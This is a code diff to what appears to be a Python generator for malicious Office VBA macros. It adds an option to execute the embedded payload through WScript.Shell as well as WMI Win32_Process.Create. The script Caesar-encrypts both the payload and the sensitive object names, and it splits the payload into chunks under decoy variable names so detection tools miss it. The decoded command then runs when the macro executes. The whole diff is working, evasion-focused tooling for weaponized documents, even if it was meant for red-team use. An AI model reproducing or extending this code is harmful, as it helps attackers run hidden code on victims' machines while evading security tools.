@@ -29,6 +29,10 @@ try:
     caesar_shift = int(sys.argv[3])
   else:
     caesar_shift = 17
+  if len(sys.argv) > 4:
+    run_type = sys.argv[4]
+  else:
+    run_type = "wscript"
 except:
   help()
 
@@ -88,11 +92,20 @@ payload = vba_compatible_encrypt(payload, caesar_shift)
 for i in range(0, len(payload), 50):
   macro_payload = macro_payload + "        Apples = Apples + " + '"' + payload[i:i + 50] + '"\n'
 
-winmgts = "winmgmts:"
-winmgts = vba_compatible_encrypt(winmgts, caesar_shift)
-win32_process = "Win32_Process"
-win32_process = vba_compatible_encrypt(win32_process, caesar_shift)
-macro_payload = macro_payload + f"""
+if run_type == "wscript":
+  wscript_shell = "WScript.Shell"
+  wscript_shell = vba_compatible_encrypt(wscript_shell, caesar_shift)
+  macro_payload = macro_payload + f"""
+  Water = Nuts(Apples)
+  CreateObject(Nuts("{wscript_shell}")).Run Water
+End Sub
+"""
+else:
+  winmgts = "winmgmts:"
+  winmgts = vba_compatible_encrypt(winmgts, caesar_shift)
+  win32_process = "Win32_Process"
+  win32_process = vba_compatible_encrypt(win32_process, caesar_shift)
+  macro_payload = macro_payload + f"""
   Water = Nuts(Apples)
   GetObject(Nuts("{winmgts}")).Get(Nuts("{win32_process}")).Create Water, Tea, Coffee, Napkin
 
